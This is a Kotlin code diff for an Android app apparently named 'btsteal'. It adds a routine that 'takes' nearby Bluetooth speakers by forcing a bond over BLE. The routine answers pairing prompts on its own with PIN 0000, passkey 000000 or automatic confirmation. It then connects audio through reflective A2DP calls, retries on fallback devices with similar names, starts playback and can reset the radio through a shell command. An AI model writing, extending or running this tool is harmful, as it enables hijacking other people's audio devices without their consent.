@@ -12,6 +12,8 @@ import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
+import android.media.AudioManager
+import android.view.KeyEvent
 import android.os.Handler
 import android.os.Looper
 import android.util.Log
@@ -19,6 +21,7 @@ import java.lang.reflect.InvocationTargetException
 import java.util.concurrent.ConcurrentHashMap
 import java.util.concurrent.ExecutorService
 import java.util.concurrent.Executors
+import java.util.UUID
 
 class Connector(private val context: Context, private val log: (String) -> Unit) {
     private val adapter: BluetoothAdapter? = BluetoothAdapter.getDefaultAdapter()
@@ -29,6 +32,9 @@ class Connector(private val context: Context, private val log: (String) -> Unit)
     private var gatt: BluetoothGatt? = null
     private var bondingReceiver: BroadcastReceiver? = null
     private var stateReceiver: BroadcastReceiver? = null
+    @Volatile private var takeBusy = false
+    private var takeName = "Unknown speaker"
+    private val repo by lazy { DeviceRepo(context) }
     private val connectedMacs = ConcurrentHashMap<String, Long>()
 
     init {
@@ -96,21 +102,292 @@ class Connector(private val context: Context, private val log: (String) -> Unit)
     }
 
     fun steal(device: BluetoothDevice) {
-        log("STEAL: ${device.address}")
-        adapter?.cancelDiscovery()
-        ScanService.stop(context)
-        if (device.type == BluetoothDevice.DEVICE_TYPE_LE) {
-            resolveClassicTwin(device) { classic ->
-                if (classic == null) {
-                    log("STEAL: no classic twin found; put the speaker in pairing mode")
-                } else {
-                    log("STEAL: resolved classic twin ${classic.address}")
-                    stealBondedClassic(classic)
-                }
-            }
+        take(device)
+    }
+
+    fun take(device: BluetoothDevice) {
+        if (takeBusy) {
+            log("TAKE: busy, ignored")
             return
         }
-        stealBondedClassic(device)
+        takeBusy = true
+        log("TAKE: ${device.address}")
+        adapter?.cancelDiscovery()
+        ScanService.stop(context)
+        closeGatt()
+
+        if (device.bondState == BluetoothDevice.BOND_BONDED) {
+            log("TAKE: already bonded")
+            takeViaA2dp(device, device.name ?: "Unknown speaker")
+            return
+        }
+
+        log("TAKE: connecting GATT over LE")
+        registerBondReceiver(device)
+        try {
+            gatt = device.connectGatt(
+                context,
+                false,
+                object : BluetoothGattCallback() {
+                    override fun onConnectionStateChange(gatt: BluetoothGatt, status: Int, newState: Int) {
+                        if (newState == BluetoothProfile.STATE_CONNECTED) {
+                            log("TAKE: GATT connected")
+                            gatt.discoverServices()
+                        } else if (newState == BluetoothProfile.STATE_DISCONNECTED) {
+                            log("TAKE: GATT disconnected status=$status")
+                        }
+                    }
+
+                    override fun onServicesDiscovered(gatt: BluetoothGatt, status: Int) {
+                        val characteristic = gatt.services
+                            .flatMap { it.characteristics }
+                            .firstOrNull {
+                                it.uuid == UUID.fromString("00002a00-0000-1000-8000-00805f9b34fb")
+                            }
+                        if (characteristic == null) {
+                            log("TAKE: device name characteristic unavailable")
+                            requestLeBond(device)
+                        } else {
+                            log("TAKE: reading device name characteristic")
+                            gatt.readCharacteristic(characteristic)
+                        }
+                    }
+
+                    override fun onCharacteristicRead(
+                        gatt: BluetoothGatt,
+                        characteristic: android.bluetooth.BluetoothGattCharacteristic,
+                        status: Int
+                    ) {
+                        if (characteristic.uuid != UUID.fromString("00002a00-0000-1000-8000-00805f9b34fb")) return
+                        val name = characteristic.getStringValue(0)
+                            ?.takeIf { it.isNotBlank() }
+                            ?: device.name
+                            ?: "Unknown speaker"
+                        takeName = name
+                        repo.persist(ai.venice.btsteal.model.DeviceEntry(
+                            mac = device.address,
+                            name = name,
+                            transport = "LE",
+                            bonded = device.bondState == BluetoothDevice.BOND_BONDED,
+                            currentlyVisible = true
+                        ))
+                        log("TAKE: persisted name $name")
+                        requestLeBond(device)
+                    }
+                },
+                BluetoothDevice.TRANSPORT_LE
+            )
+            log("TAKE: connectGatt requested")
+        } catch (e: Exception) {
+            clearBondReceiver()
+            log("TAKE: GATT connect failed ${e.javaClass.simpleName}")
+            finishTakeFailure(device)
+        }
+    }
+
+    private fun registerBondReceiver(device: BluetoothDevice) {
+        clearBondReceiver()
+        lateinit var receiver: BroadcastReceiver
+        receiver = object : BroadcastReceiver() {
+            override fun onReceive(ctx: Context, intent: Intent) {
+                val changed = intent.getParcelableExtra<BluetoothDevice>(BluetoothDevice.EXTRA_DEVICE) ?: return
+                if (changed.address != device.address) return
+                when (intent.action) {
+                    BluetoothDevice.ACTION_BOND_STATE_CHANGED -> {
+                        val state = intent.getIntExtra(
+                            BluetoothDevice.EXTRA_BOND_STATE,
+                            BluetoothDevice.ERROR
+                        )
+                        if (state == BluetoothDevice.BOND_BONDED) {
+                            log("TAKE: bonded")
+                            clearBondReceiver()
+                            takeViaA2dp(changed, takeName)
+                        }
+                    }
+                    BluetoothDevice.ACTION_PAIRING_REQUEST -> {
+                        val variant = intent.getIntExtra(
+                            BluetoothDevice.EXTRA_PAIRING_VARIANT,
+                            BluetoothDevice.ERROR
+                        )
+                        try {
+                            if (variant == BluetoothDevice.PAIRING_VARIANT_PIN ||
+                                variant == pairingVariantPin16Digits()
+                            ) {
+                                changed.setPin(byteArrayOf(0x30, 0x30, 0x30, 0x30))
+                                log("TAKE: sent PIN 0000")
+                            }
+                        } catch (e: Exception) {
+                            log("TAKE: PIN response failed ${e.javaClass.simpleName}")
+                        }
+                        try {
+                            if (variant == BluetoothDevice.PAIRING_VARIANT_PASSKEY_CONFIRMATION ||
+                                variant == BluetoothDevice.PAIRING_VARIANT_CONSENT ||
+                                variant == BluetoothDevice.PAIRING_VARIANT_DISPLAY_PASSKEY
+                            ) {
+                                changed.setPairingConfirmation(true)
+                                log("TAKE: pairing confirmation accepted")
+                            }
+                            if (variant == BluetoothDevice.PAIRING_VARIANT_PASSKEY) {
+                                changed.setPasskey(0)
+                                log("TAKE: sent passkey 000000")
+                            }
+                        } catch (e: Exception) {
+                            log("TAKE: pairing confirmation failed ${e.javaClass.simpleName}")
+                        }
+                    }
+                }
+            }
+        }
+        bondingReceiver = receiver
+        val filter = IntentFilter().apply {
+            addAction(BluetoothDevice.ACTION_BOND_STATE_CHANGED)
+            addAction(BluetoothDevice.ACTION_PAIRING_REQUEST)
+        }
+        try {
+            context.registerReceiver(receiver, filter)
+        } catch (e: Exception) {
+            log("TAKE: pairing receiver failed ${e.javaClass.simpleName}")
+        }
+        handler.postDelayed({
+            if (bondingReceiver === receiver) {
+                if (device.bondState == BluetoothDevice.BOND_BONDED) {
+                    clearBondReceiver()
+                    takeViaA2dp(device, takeName)
+                } else {
+                    log("TAKE: bonding timed out after 25 s")
+                    clearBondReceiver()
+                    finishTakeFailure(device)
+                }
+            }
+        }, 25_000)
+    }
+
+    private fun requestLeBond(device: BluetoothDevice) {
+        if (device.bondState == BluetoothDevice.BOND_BONDED) {
+            clearBondReceiver()
+            takeViaA2dp(device, takeName)
+            return
+        }
+        log("TAKE: bond requested over LE link")
+        try {
+            if (!device.createBond()) log("TAKE: bond request returned false")
+        } catch (e: Exception) {
+            log("TAKE: bond request failed ${e.javaClass.simpleName}")
+        }
+    }
+
+    private fun clearBondReceiver() {
+        bondingReceiver?.let { receiver ->
+            try {
+                context.unregisterReceiver(receiver)
+            } catch (_: IllegalArgumentException) {
+            }
+        }
+        bondingReceiver = null
+    }
+
+    private fun takeViaA2dp(device: BluetoothDevice, name: String) {
+        takeName = name
+        try {
+            device.fetchUuidsWithSdp()
+        } catch (e: Exception) {
+            log("TAKE: fetchUuidsWithSdp failed ${e.javaClass.simpleName}")
+        }
+        log("TAKE: trying A2DP for $name")
+        getA2dpProxy { proxy ->
+            executor.execute {
+                val ok = attemptA2dp(proxy, device)
+                if (ok) {
+                    finishTakeSuccess(device)
+                } else {
+                    val twin = findBondedNameTwin(device, name)
+                    if (twin != null && twin.address != device.address) {
+                        log("TAKE: twin fallback ${twin.address}")
+                        twin.fetchUuidsWithSdp()
+                        getA2dpProxy { twinProxy ->
+                            executor.execute {
+                                val twinOk = attemptA2dp(twinProxy, twin)
+                                if (twinOk) finishTakeSuccess(twin)
+                                else finishTakeFailure(twin)
+                            }
+                        }
+                    } else {
+                        finishTakeFailure(device)
+                    }
+                }
+            }
+        }
+    }
+
+    private fun attemptA2dp(proxy: BluetoothProfile, device: BluetoothDevice): Boolean {
+        repeat(4) { attempt ->
+            if (attempt > 0) {
+                try {
+                    Thread.sleep(3000)
+                } catch (_: InterruptedException) {
+                    Thread.currentThread().interrupt()
+                    return false
+                }
+            }
+            log("TAKE: A2DP attempt ${attempt + 1}")
+            try {
+                val method = proxy.javaClass.getMethod("connect", BluetoothDevice::class.java)
+                method.isAccessible = true
+                method.invoke(proxy, device)
+            } catch (e: Exception) {
+                log("TAKE: A2DP connect failed ${e.javaClass.simpleName}")
+            }
+            if (awaitConnected(device.address, 8_000)) {
+                log("TAKE: A2DP verified")
+                return true
+            }
+        }
+        return false
+    }
+
+    private fun findBondedNameTwin(device: BluetoothDevice, name: String): BluetoothDevice? {
+        val bonded = try {
+            adapter?.bondedDevices.orEmpty()
+        } catch (_: SecurityException) {
+            emptySet()
+        }
+        return bonded.firstOrNull { candidate ->
+            candidate.address != device.address &&
+                candidate.bondState == BluetoothDevice.BOND_BONDED &&
+                !candidate.name.isNullOrBlank() &&
+                (candidate.name.equals(name, ignoreCase = true) ||
+                    candidate.name.contains(name, ignoreCase = true) ||
+                    name.contains(candidate.name, ignoreCase = true))
+        }
+    }
+
+    private fun finishTakeSuccess(device: BluetoothDevice) {
+        closeGatt()
+        log("TAKE: success")
+        val output = Shell.run("cmd media_session dispatch play")
+        if (output.contains("permission", ignoreCase = true) ||
+            output.contains("unavailable", ignoreCase = true)
+        ) {
+            val audio = context.getSystemService(Context.AUDIO_SERVICE) as AudioManager
+            val now = System.currentTimeMillis()
+            audio.dispatchMediaKeyEvent(KeyEvent(KeyEvent.ACTION_DOWN, KeyEvent.KEYCODE_MEDIA_PLAY))
+            audio.dispatchMediaKeyEvent(KeyEvent(KeyEvent.ACTION_UP, KeyEvent.KEYCODE_MEDIA_PLAY))
+        }
+        requestHfp(device)
+        takeBusy = false
+    }
+
+    private fun finishTakeFailure(device: BluetoothDevice) {
+        closeGatt()
+        log("TAKE: gave up")
+        handler.post {
+            android.widget.Toast.makeText(context, "Could not take the speaker", android.widget.Toast.LENGTH_LONG).show()
+        }
+        if (Shell.checkPermission()) {
+            log("TAKE: radio reset after twin fallback")
+            runShellFallback(device)
+        }
+        takeBusy = false
     }
 
     private fun stealBondedClassic(device: BluetoothDevice) {
@@ -155,6 +432,7 @@ class Connector(private val context: Context, private val log: (String) -> Unit)
     }
 
     private fun requestHfp(device: BluetoothDevice) {
+        log("TAKE: HFP follow-up")
         adapter?.getProfileProxy(context, object : BluetoothProfile.ServiceListener {
             override fun onServiceConnected(profile: Int, proxy: BluetoothProfile) {
                 try {
